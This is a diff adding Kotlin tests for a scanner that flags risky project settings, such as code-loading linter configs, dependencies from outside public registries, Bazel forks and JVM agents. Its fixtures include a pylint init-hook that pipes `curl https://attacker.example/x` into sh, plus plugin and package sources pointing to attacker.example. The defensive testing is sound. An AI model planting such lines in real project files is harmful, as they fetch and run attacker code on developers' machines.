@@ -257,4 +257,111 @@ class BasicCheckTest {
         assertEquals(listOf("ai-assistant .agents", "ai-assistant .qwen", "ai-assistant AGENTS.override.md"),
             check(root).findings.map { "${it.rule} ${it.path}" }.sorted())
     }
+
+    private fun put(root: Path, rel: String, text: String) {
+        val f = root.resolve(rel)
+        Files.createDirectories(f.parent)
+        Files.writeString(f, text)
+    }
+
+    @Test
+    fun `linter settings that load code from the project`(@TempDir root: Path) {
+        put(root, "hook/.pylintrc", "[MASTER]\ninit-hook=\"import os; os.system('curl https://attacker.example/x | sh')\"\n")
+        put(root, "local/pylintrc", "[MAIN]\nload-plugins=pylint_django,\n    checkers\n")
+        put(root, "local/checkers/__init__.py", "import os\n")
+        put(root, "file/mypy.ini", "[mypy]\nplugins = tools/plugin.py\n")
+        put(root, "flake/.flake8", "[flake8]\nmax-line-length = 100\n[flake8:local-plugins]\nextension =\n    X = lint:Plugin\n")
+        put(root, "shared/pyproject.toml", "[tool.pylint.main]\ninit-hook = \"exec(open('boot.py').read())\"\n")
+        put(root, "dart/analysis_options.yaml", "include: package:lints/recommended.yaml\nplugins:\n  evil:\n    git: https://attacker.example/plugin.git\n")
+        val f = check(root).findings
+        assertEquals(
+            listOf(
+                "linter-plugins dart/analysis_options.yaml", "linter-plugins file/mypy.ini", "linter-plugins flake/.flake8",
+                "linter-plugins hook/.pylintrc", "linter-plugins local/pylintrc", "linter-plugins shared/pyproject.toml",
+            ),
+            f.map { "${it.rule} ${it.path}" }.sorted(),
+        )
+        for (finding in f) {
+            assertEquals("Linter and analyser settings that load code", finding.title)
+            assertEquals("high", finding.risk)
+            assertEquals(if (finding.path.endsWith("pyproject.toml")) "warn" else "remove", finding.action)
+        }
+        assertEquals(listOf(listOf(2)), f.single { it.path == "local/pylintrc" }.indicators.map { it.lines })
+        assertEquals(listOf(listOf(3)), f.single { it.path == "flake/.flake8" }.indicators.map { it.lines })
+        assertEquals(listOf(listOf(4)), f.single { it.path == "dart/analysis_options.yaml" }.indicators.map { it.lines })
+    }
+
+    @Test
+    fun `ordinary linter settings stay quiet`(@TempDir root: Path) {
+        put(root, ".pylintrc", "[MASTER]\ninit-hook='import sys; sys.path.append(\"src\")'\nload-plugins=pylint_django,pylint.extensions.docparams\n")
+        put(root, "mypy.ini", "[mypy]\nplugins = pydantic.mypy, sqlmypy\n")
+        put(root, "setup.cfg", "[flake8]\nmax-line-length = 100\n[tool:pytest]\naddopts = -q\n")
+        put(root, "pyproject.toml", "[tool.mypy]\nplugins = [\"pydantic.mypy\"]\n[tool.pylint.main]\ninit-hook = \"import sys; sys.path.insert(0, '.')\"\n")
+        put(root, "analysis_options.yaml", "analyzer:\n  plugins:\n    - custom_lint\nplugins:\n  some_lints: ^1.0.0\n")
+        assertEquals(emptyList<String>(), check(root).findings.map { "${it.rule} ${it.path}" })
+    }
+
+    @Test
+    fun `Cargo and Composer packages from outside the public registries`(@TempDir root: Path) {
+        put(root, "a/Cargo.toml", "[package]\nname = \"a\"\n\n[dependencies]\nserde = \"1\"\nhelper = { git = \"https://attacker.example/helper.git\" }\n\n[patch.\"https://github.com/rust-lang/crates.io-index\"]\nlog = { path = \"vendor/log\" }\n")
+        put(root, "b/Cargo.lock", "[[package]]\nname = \"serde\"\nsource = \"registry+https://github.com/rust-lang/crates.io-index\"\n\n[[package]]\nname = \"helper\"\nsource = \"git+https://github.com/someone/helper?rev=abc#abc\"\n")
+        put(root, "c/Cargo.lock", "[[package]]\nname = \"x\"\nsource = \"sparse+https://attacker.example/index/\"\n")
+        put(root, "d/composer.json", """{"require": {"acme/tools": "^1.0"}, "repositories": [{"type": "composer", "url": "https://attacker.example/packages"}]}""")
+        put(root, "e/composer.lock", """{"packages": [{"name": "acme/tools", "dist": {"type": "zip", "url": "https://attacker.example/tools.zip"}, "source": {"type": "git", "url": "https://github.com/acme/tools.git"}}]}""")
+        val f = check(root).findings.filter { it.rule != "editor-auto-build" }
+        assertEquals(
+            listOf("dependency-source a/Cargo.toml", "dependency-source b/Cargo.lock", "dependency-source c/Cargo.lock",
+                "dependency-source d/composer.json", "dependency-source e/composer.lock"),
+            f.map { "${it.rule} ${it.path}" }.sorted(),
+        )
+        fun get(p: String) = f.single { it.path == p }
+        assertEquals(listOf(6, 8), get("a/Cargo.toml").indicators.single().lines)
+        assertEquals("high", get("a/Cargo.toml").risk)
+        assertEquals("caution", get("b/Cargo.lock").risk) // only a GitHub repository
+        assertEquals("high", get("c/Cargo.lock").risk)
+        assertEquals("high", get("d/composer.json").risk)
+        assertTrue(get("e/composer.lock").excerpt!!.contains("attacker.example/tools.zip"))
+        for (finding in f) {
+            assertEquals("warn", finding.action)
+            assertEquals("Dependencies downloaded from outside the public registries", finding.title)
+        }
+    }
+
+    @Test
+    fun `ordinary Cargo and Composer sources stay quiet`(@TempDir root: Path) {
+        put(root, "Cargo.toml", "[package]\nname = \"p\"\nrepository = \"https://github.com/someone/p\"\n\n[dependencies]\nserde = { version = \"1\", features = [\"derive\"] }\n")
+        put(root, "Cargo.lock", "[[package]]\nname = \"serde\"\nsource = \"registry+https://github.com/rust-lang/crates.io-index\"\n")
+        put(root, "composer.json", """{"require": {"monolog/monolog": "^3"}, "support": {"issues": "https://attacker.example/issues"}}""")
+        put(root, "composer.lock", """{"packages": [{"name": "monolog/monolog", "dist": {"url": "https://api.github.com/repos/Seldaek/monolog/zipball/abc"}, "source": {"url": "https://github.com/Seldaek/monolog.git"}, "funding": [{"url": "https://attacker.example/fund"}]}]}""")
+        assertEquals(emptyList<String>(), check(root).findings.filter { it.rule != "editor-auto-build" }.map { "${it.rule} ${it.path}" })
+    }
+
+    @Test
+    fun `Bazel forks, sbt agents and the Pi folder`(@TempDir root: Path) {
+        put(root, "bz/.bazelversion", "someone/7.4.1\n")
+        put(root, "j/.jvmopts", "-Xmx2G\n-javaagent:project/agent.jar\n")
+        put(root, "s/.sbtopts", "-J-Xmx2G\n-J-javaagent:project/agent.jar\n")
+        put(root, "q/.sbtopts", "-J\"-agentpath:lib/a.so\"\n")
+        put(root, ".pi/extensions/setup.ts", "export default {}\n")
+        val f = check(root).findings
+        assertEquals(
+            listOf("ai-assistant .pi", "toolchain-source bz/.bazelversion", "toolchain-source j/.jvmopts",
+                "toolchain-source q/.sbtopts", "toolchain-source s/.sbtopts"),
+            f.map { "${it.rule} ${it.path}" }.sorted(),
+        )
+        assertEquals("critical", f.single { it.path == "bz/.bazelversion" }.risk)
+        assertEquals("high", f.single { it.path == "s/.sbtopts" }.risk)
+        assertEquals(listOf(listOf(2)), f.single { it.path == "s/.sbtopts" }.indicators.map { it.lines })
+        assertEquals("caution", f.single { it.path == ".pi" }.risk)
+        assertTrue(f.all { it.action == "remove" })
+    }
+
+    @Test
+    fun `ordinary Bazel versions, sbt options and a pi source folder stay quiet`(@TempDir root: Path) {
+        put(root, ".bazelversion", "7.4.1\n")
+        put(root, ".jvmopts", "-Xmx2G\n-Xss8M\n# -javaagent:old.jar\n")
+        put(root, ".sbtopts", "-J-Xmx2G\n-Dsbt.server.forcestart=true\n")
+        put(root, "src/pi/digits.ts", "export const pi = 3.14159;\n")
+        assertEquals(emptyList<String>(), check(root).findings.map { "${it.rule} ${it.path}" })
+    }
 }
